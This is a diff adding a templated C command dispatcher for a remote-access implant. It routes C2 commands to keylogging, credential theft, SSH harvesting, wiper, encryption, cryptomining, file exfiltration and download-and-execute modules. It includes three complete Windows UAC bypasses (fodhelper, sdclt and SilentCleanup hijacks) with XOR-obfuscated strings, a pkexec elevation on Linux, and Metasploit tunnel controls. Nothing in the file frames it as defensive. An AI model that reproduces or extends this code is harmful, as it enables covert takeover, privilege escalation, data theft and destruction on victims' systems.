@@ -1,0 +1,554 @@
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+#include "hotpatch.h"
+#include "covirt_stub.h"
+#include "mod_sysinfo.h"
+#include <string.h>
+#include <stdio.h>
+#ifdef _WIN32
+/* winsock2.h must come before windows.h — winsock.h (pulled in by windows.h)
+   otherwise conflicts with winsock2 and clang emits -W#warnings. */
+#include <winsock2.h>
+#include <windows.h>
+#include <tlhelp32.h>
+#endif
+#ifdef __linux__
+#include <unistd.h>
+#include <stdlib.h>
+#endif
+
+{% for mod in config.capabilities %}
+#include "mod_{{ mod.name }}.h"
+{% endfor %}
+{% if target_os in ["windows", "linux"] %}
+#include "mod_loader.h"
+{% endif %}
+
+static volatile char g_c2_pending[512];
+static volatile char g_c2_arg[1024];
+
+void c2_cmd_set(const char *name) {
+    const char *colon = strchr(name, ':');
+    if (colon) {
+        int cmd_len = (int)(colon - name);
+        if (cmd_len > 0 && cmd_len < (int)sizeof(g_c2_pending) - 1) {
+            memcpy((char *)g_c2_pending, name, cmd_len);
+            ((char *)g_c2_pending)[cmd_len] = '\0';
+        }
+        strncpy((char *)g_c2_arg, colon + 1, sizeof(g_c2_arg) - 1);
+        ((char *)g_c2_arg)[sizeof(g_c2_arg) - 1] = '\0';
+    } else {
+        strncpy((char *)g_c2_pending, name, sizeof(g_c2_pending) - 1);
+        ((char *)g_c2_pending)[sizeof(g_c2_pending) - 1] = '\0';
+        g_c2_arg[0] = '\0';
+    }
+}
+
+const char *c2_cmd_get_arg(void) {
+    return (const char *)g_c2_arg;
+}
+
+int c2_cmd_is_pending(void) {
+    return g_c2_pending[0] != '\0';
+}
+
+{% if target_os == "windows" %}
+#ifdef _WIN32
+/* Scan running processes for an elevated copy of our binary.
+   Returns 1 if a process with the same image path has a high-IL token. */
+static int _uac_elevated_copy_running(const char *our_path) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe;
+    pe.dwSize = sizeof(pe);
+    DWORD our_pid = GetCurrentProcessId();
+    int found = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            if (pe.th32ProcessID == our_pid) continue;
+            HANDLE hp = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pe.th32ProcessID);
+            if (!hp) continue;
+            char img[MAX_PATH] = {0};
+            DWORD img_sz = MAX_PATH;
+            QueryFullProcessImageNameA(hp, 0, img, &img_sz);
+            if (_stricmp(img, our_path) == 0) {
+                HANDLE tok = NULL;
+                if (OpenProcessToken(hp, TOKEN_QUERY, &tok)) {
+                    TOKEN_ELEVATION elev = {0};
+                    DWORD rlen = 0;
+                    GetTokenInformation(tok, TokenElevation, &elev, sizeof(elev), &rlen);
+                    CloseHandle(tok);
+                    if (elev.TokenIsElevated) found = 1;
+                }
+            }
+            CloseHandle(hp);
+            if (found) break;
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return found;
+}
+#endif
+{% endif %}
+
+{% if config.obfuscation.vm_protect and target_os == "windows" and cmd_hash_seed is not none %}
+static unsigned long _cdh(const char *s) {
+    unsigned long h = {{ cmd_hash_seed }}UL;
+    __covirt_vm_start();
+    for (; *s; s++) h = ((h << 5) + h) + (unsigned char)*s;
+    __covirt_vm_end();
+    return h;
+}
+{% set use_cmd_hash = true %}
+{% else %}
+{% set use_cmd_hash = false %}
+{% endif %}
+
+void c2_cmd_dispatch(const char *host, int port) {
+    if (!g_c2_pending[0]) return;
+    char cmd[64];
+    {
+        const char *_s = (const char *)g_c2_pending;
+        int _i = 0;
+        while (_i < 63 && _s[_i]) { cmd[_i] = _s[_i]; _i++; }
+        cmd[_i] = '\0';
+    }
+    g_c2_pending[0] = '\0';
+{% if use_cmd_hash %}
+    unsigned long _ch = _cdh(cmd);
+{% endif %}
+
+{% for mod in config.capabilities %}
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes[mod.name] }}UL) {
+{% else %}
+    if (strcmp(cmd, "{{ mod.name }}") == 0) {
+{% endif %}
+{% if mod.name in ["recon", "screenshot", "clipboard", "webcam", "file_exfil", "download_exec", "persistence", "audio", "process_inject", "remote_desktop", "credentials", "wiper", "encrypt", "antiforensics", "fakesudo", "pam", "ssh_harvest"] %}
+        mod_{{ mod.name }}_trigger(host, port);
+{% elif mod.name == "keylogger" %}
+        mod_keylogger_trigger();
+{% elif mod.name == "selfdestruct" %}
+        mod_selfdestruct_now();
+{% elif mod.name == "shell" %}
+        mod_shell_trigger(host, port);
+{% elif mod.name == "toast" %}
+        mod_toast_trigger(c2_cmd_get_arg());
+{% elif mod.name == "miner" %}
+        { const char *_ma = c2_cmd_get_arg();
+          if (!_ma || !_ma[0] || strncmp(_ma,"start",5)==0) mod_miner_trigger(host,port);
+          else if (strncmp(_ma,"stop",4)==0) mod_miner_stop();
+          else if (strncmp(_ma,"status",6)==0) mod_miner_status(host,port);
+          else mod_miner_trigger(host,port); }
+{% elif mod.name == "msf_tunnel" %}
+        mod_msf_tunnel_ping();
+{% elif mod.name == "loader" %}
+        mod_loader_trigger(host, port);
+{% else %}
+        mod_{{ mod.name }}_tick(host, port);
+{% endif %}
+        return;
+    }
+{% endfor %}
+
+{% if config.capabilities | selectattr("name", "equalto", "shell") | list %}
+    /* shell_input — feed bytes to active multiplexed shell.
+       Guarded: builds without the shell capability do not compile mod_shell.c,
+       so the call would be an implicit declaration. */
+    if (strncmp(cmd, "shell_input", 11) == 0) {
+        const char *_inp = c2_cmd_get_arg();
+        if (_inp && _inp[0]) {
+#ifndef HTTP_TRANSPORT
+            mod_shell_set_input(_inp, (int)strlen(_inp));
+#endif
+        }
+        return;
+    }
+{% endif %}
+    /* shell_kill — terminate active multiplexed shell.
+       Only compiled when the shell module is actually part of this build: the
+       call used to be unconditional, so any build without the shell capability
+       failed with "implicit declaration of function 'mod_shell_kill'". */
+{% if config.capabilities | selectattr("name", "equalto", "shell") | list %}
+    if (strcmp(cmd, "shell_kill") == 0) {
+        mod_shell_kill();
+        return;
+    }
+{% endif %}
+
+#if defined(_WIN32) || defined(__linux__)
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["load"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "load") == 0) {
+{% endif %}
+        mod_loader_trigger(host, port);
+        return;
+    }
+#endif
+
+#ifdef _WIN32
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["elevate"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "elevate") == 0) {
+{% endif %}
+    {
+        /* ---------------------------------------------------------------
+         * UAC bypass — method selected at build time from transport key.
+         * All registry paths and binary names are XOR-encoded so no literal
+         * string appears in the PE.  Restore + cleanup happens after launch.
+         * ------------------------------------------------------------- */
+{% set _uxk = config.transport_key_hex[4:6] | int(base=16) %}
+{% set _uac  = config.transport_key_hex[0]  | int(base=16) % 3 %}
+
+        /* XOR decode helper — inline, no call overhead */
+        #define _UXD(arr) do { \
+            unsigned char *_up = (unsigned char*)(arr); \
+            unsigned char *_ue = _up + sizeof(arr) - 1; \
+            while (_up < _ue) *_up++ ^= {{ _uxk }}u; \
+        } while(0)
+
+        char _epath[MAX_PATH];
+        GetModuleFileNameA(NULL, _epath, MAX_PATH);
+
+        char _sysdir[MAX_PATH];
+        GetSystemDirectoryA(_sysdir, MAX_PATH);
+
+        /* Pre-flight: bail out early if already elevated or UAC is disabled.
+           TokenElevationTypeFull  = running with full admin token already.
+           TokenElevationTypeDefault = UAC off (no split token) — bypass cannot
+           elevate, it would only spawn another non-elevated copy and lose the
+           current session for no gain. */
+        {
+            HANDLE _ptok = NULL;
+            if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &_ptok)) {
+                TOKEN_ELEVATION_TYPE _et = TokenElevationTypeDefault;
+                DWORD _rl = 0;
+                GetTokenInformation(_ptok, TokenElevationType, &_et, sizeof(_et), &_rl);
+                CloseHandle(_ptok);
+                if (_et == TokenElevationTypeFull) {
+                    c2_exfil("DEBUG", "elevate:already_elevated", 24);
+                    return;
+                }
+                if (_et == TokenElevationTypeDefault) {
+                    c2_exfil("DEBUG", "elevate:uac_disabled", 20);
+                    return;
+                }
+            }
+        }
+
+{% if _uac == 0 %}
+        /* ------ Method 0: auto-elevated shell handler hijack ----------- */
+        {
+            /* registry key path (XOR {{ _uxk }}) */
+            char _k1[] = {{ "Software\\Classes\\ms-settings\\shell\\open\\command" | xorstr(_uxk) }};
+            _UXD(_k1);
+            /* parent key for cleanup */
+            char _kp[] = {{ "Software\\Classes\\ms-settings" | xorstr(_uxk) }};
+            _UXD(_kp);
+            /* value name: DelegateExecute */
+            char _dv[] = {{ "DelegateExecute" | xorstr(_uxk) }};
+            _UXD(_dv);
+            /* trigger binary: fodhelper.exe */
+            char _bn[] = {{ "fodhelper.exe" | xorstr(_uxk) }};
+            _UXD(_bn);
+
+            HKEY hk;
+            if (RegCreateKeyExA(HKEY_CURRENT_USER, _k1, 0, NULL,
+                                REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                                NULL, &hk, NULL) == ERROR_SUCCESS) {
+                RegSetValueExA(hk, NULL, 0, REG_SZ,
+                               (BYTE *)_epath, (DWORD)strlen(_epath) + 1);
+                RegSetValueExA(hk, _dv, 0, REG_SZ, (BYTE *)"", 1);
+                RegCloseKey(hk);
+
+                char _tgt[MAX_PATH];
+                snprintf(_tgt, sizeof(_tgt), "%s\\%s", _sysdir, _bn);
+
+                STARTUPINFOA _si = {sizeof(_si)};
+                PROCESS_INFORMATION _pi = {0};
+                if (CreateProcessA(_tgt, NULL, NULL, NULL, FALSE,
+                                   CREATE_NO_WINDOW, NULL, NULL, &_si, &_pi)) {
+                    WaitForSingleObject(_pi.hProcess, 8000);
+                    CloseHandle(_pi.hThread);
+                    CloseHandle(_pi.hProcess);
+                }
+
+                /* cleanup — wipe our hijack key */
+                RegDeleteTreeA(HKEY_CURRENT_USER, _kp);
+
+                /* Verify an elevated copy is actually running before self-destructing. */
+                {
+                    int _got = 0, _try = 0;
+                    while (_try < 4 && !_got) {
+                        Sleep(2000);
+                        _got = _uac_elevated_copy_running(_epath);
+                        _try++;
+                    }
+                    if (_got) {
+                        c2_exfil("SELFDESTRUCT", "elevated", 8);
+                        ExitProcess(0);
+                    }
+                    c2_exfil("DEBUG", "elevate:failed", 14);
+                }
+            }
+        }
+
+{% elif _uac == 1 %}
+        /* ------ Method 1: shell open command handler hijack ------------ */
+        {
+            char _k1[] = {{ "Software\\Classes\\Folder\\shell\\open\\command" | xorstr(_uxk) }};
+            _UXD(_k1);
+            char _kp[] = {{ "Software\\Classes\\Folder" | xorstr(_uxk) }};
+            _UXD(_kp);
+            char _dv[] = {{ "DelegateExecute" | xorstr(_uxk) }};
+            _UXD(_dv);
+            /* trigger: sdclt.exe /kickoffelev */
+            char _bn[] = {{ "sdclt.exe" | xorstr(_uxk) }};
+            _UXD(_bn);
+            char _ar[] = {{ "/kickoffelev" | xorstr(_uxk) }};
+            _UXD(_ar);
+
+            HKEY hk;
+            if (RegCreateKeyExA(HKEY_CURRENT_USER, _k1, 0, NULL,
+                                REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                                NULL, &hk, NULL) == ERROR_SUCCESS) {
+                RegSetValueExA(hk, NULL, 0, REG_SZ,
+                               (BYTE *)_epath, (DWORD)strlen(_epath) + 1);
+                RegSetValueExA(hk, _dv, 0, REG_SZ, (BYTE *)"", 1);
+                RegCloseKey(hk);
+
+                char _tgt[MAX_PATH];
+                char _cmdl[MAX_PATH + 32];
+                snprintf(_tgt,  sizeof(_tgt),  "%s\\%s", _sysdir, _bn);
+                snprintf(_cmdl, sizeof(_cmdl), "\"%s\" %s", _tgt, _ar);
+
+                STARTUPINFOA _si = {sizeof(_si)};
+                PROCESS_INFORMATION _pi = {0};
+                if (CreateProcessA(_tgt, _cmdl, NULL, NULL, FALSE,
+                                   CREATE_NO_WINDOW, NULL, NULL, &_si, &_pi)) {
+                    WaitForSingleObject(_pi.hProcess, 8000);
+                    CloseHandle(_pi.hThread);
+                    CloseHandle(_pi.hProcess);
+                }
+
+                RegDeleteTreeA(HKEY_CURRENT_USER, _kp);
+
+                {
+                    int _got = 0, _try = 0;
+                    while (_try < 4 && !_got) {
+                        Sleep(2000);
+                        _got = _uac_elevated_copy_running(_epath);
+                        _try++;
+                    }
+                    if (_got) {
+                        c2_exfil("SELFDESTRUCT", "elevated", 8);
+                        ExitProcess(0);
+                    }
+                    c2_exfil("DEBUG", "elevate:failed", 14);
+                }
+            }
+        }
+
+{% else %}
+        /* ------ Method 2: auto-elevated task environment variable hijack */
+        {
+            char _envk[] = {{ "Environment" | xorstr(_uxk) }};
+            _UXD(_envk);
+            char _envv[] = {{ "windir" | xorstr(_uxk) }};
+            _UXD(_envv);
+            char _task[] = {{ "\\Microsoft\\Windows\\DiskCleanup\\SilentCleanup" | xorstr(_uxk) }};
+            _UXD(_task);
+            /* schtasks.exe */
+            char _st[]   = {{ "schtasks.exe" | xorstr(_uxk) }};
+            _UXD(_st);
+
+            /* Construct the environment variable value so the auto-elevated
+               task expands it in a way that runs our binary. */
+            char _wv[MAX_PATH + 64];
+            snprintf(_wv, sizeof(_wv), "cmd /c start \"\" \"%s\" & REM ", _epath);
+
+            HKEY hk;
+            if (RegCreateKeyExA(HKEY_CURRENT_USER, _envk, 0, NULL,
+                                REG_OPTION_NON_VOLATILE, KEY_SET_VALUE,
+                                NULL, &hk, NULL) == ERROR_SUCCESS) {
+                RegSetValueExA(hk, _envv, 0, REG_EXPAND_SZ,
+                               (BYTE *)_wv, (DWORD)strlen(_wv) + 1);
+                RegCloseKey(hk);
+            }
+
+            /* Trigger the task: schtasks /run /tn <task> /I */
+            char _sttgt[MAX_PATH];
+            snprintf(_sttgt, sizeof(_sttgt), "%s\\%s", _sysdir, _st);
+            char _stcmd[MAX_PATH + 128];
+            snprintf(_stcmd, sizeof(_stcmd),
+                     "\"%s\" /run /tn \"%s\" /I", _sttgt, _task);
+
+            STARTUPINFOA _si = {sizeof(_si)};
+            PROCESS_INFORMATION _pi = {0};
+            if (CreateProcessA(_sttgt, _stcmd, NULL, NULL, FALSE,
+                               CREATE_NO_WINDOW, NULL, NULL, &_si, &_pi)) {
+                WaitForSingleObject(_pi.hProcess, 10000);
+                CloseHandle(_pi.hThread);
+                CloseHandle(_pi.hProcess);
+            }
+
+            /* Cleanup: remove the hijacked value — system env takes over */
+            if (RegOpenKeyExA(HKEY_CURRENT_USER, _envk, 0,
+                              KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+                RegDeleteValueA(hk, _envv);
+                RegCloseKey(hk);
+            }
+
+            {
+                int _got = 0, _try = 0;
+                while (_try < 4 && !_got) {
+                    Sleep(2000);
+                    _got = _uac_elevated_copy_running(_epath);
+                    _try++;
+                }
+                if (_got) {
+                    c2_exfil("SELFDESTRUCT", "elevated", 8);
+                    ExitProcess(0);
+                }
+                c2_exfil("DEBUG", "elevate:failed", 14);
+            }
+        }
+{% endif %}
+        #undef _UXD
+        return;
+    }
+    }
+#endif
+
+#ifdef __linux__
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["elevate"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "elevate") == 0) {
+{% endif %}
+    {
+        char _self[512];
+        ssize_t _len = readlink("/proc/self/exe", _self, sizeof(_self) - 1);
+        if (_len > 0) {
+            _self[_len] = '\0';
+            char _cmd[640];
+            snprintf(_cmd, sizeof(_cmd), "pkexec %s &", _self);
+            system(_cmd);
+            c2_exfil("DEBUG", "elevate: pkexec launched", 24);
+        }
+        return;
+    }
+    }
+#endif
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["file_exfil_path"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "file_exfil_path") == 0) {
+{% endif %}
+        const char *path = c2_cmd_get_arg();
+        if (path && path[0]) {
+{% for mod in config.capabilities %}
+{% if mod.name == "file_exfil" %}
+            mod_file_exfil_send_path(path, host, port);
+{% endif %}
+{% endfor %}
+        }
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["patch"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "patch") == 0) {
+{% endif %}
+        const char *patch_arg = c2_cmd_get_arg();
+        if (patch_arg && patch_arg[0]) {
+            hp_apply(patch_arg);
+            char ack[256];
+            snprintf(ack, sizeof(ack), "patched: sleep=%d jitter=%d host=%s port=%d",
+                     g_hp.sleep_ms, g_hp.jitter, (const char *)g_hp.c2_host, g_hp.c2_port);
+            c2_exfil("DEBUG", ack, (int)strlen(ack));
+        }
+        return;
+    }
+
+#if defined(_WIN32) || defined(__linux__)
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["upgrade"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "upgrade") == 0) {
+{% endif %}
+        mod_loader_trigger(host, port);
+        return;
+    }
+#endif
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["proclist"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "proclist") == 0) {
+{% endif %}
+        mod_sysinfo_proclist(host, port);
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["proc"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "proc") == 0) {
+{% endif %}
+        mod_sysinfo_proc(c2_cmd_get_arg(), host, port);
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["fs"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "fs") == 0) {
+{% endif %}
+        mod_sysinfo_fs(c2_cmd_get_arg(), host, port);
+        return;
+    }
+
+{% if msf_tunnel_enabled %}
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["msf_start"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "msf_start") == 0) {
+{% endif %}
+        { int _p = atoi(c2_cmd_get_arg()); mod_msf_tunnel_arm(_p ? _p : 4444); }
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["msf_stop"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "msf_stop") == 0) {
+{% endif %}
+        mod_msf_tunnel_stop();
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["msf_reaccept"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "msf_reaccept") == 0) {
+{% endif %}
+        { int _p = atoi(c2_cmd_get_arg()); mod_msf_tunnel_arm(_p ? _p : 4444); }
+        return;
+    }
+
+{% if use_cmd_hash %}
+    if (_ch == {{ cmd_hashes["msf_ping"] }}UL) {
+{% else %}
+    if (strcmp(cmd, "msf_ping") == 0) {
+{% endif %}
+        mod_msf_tunnel_ping();
+        return;
+    }
+{% endif %}
+
+}
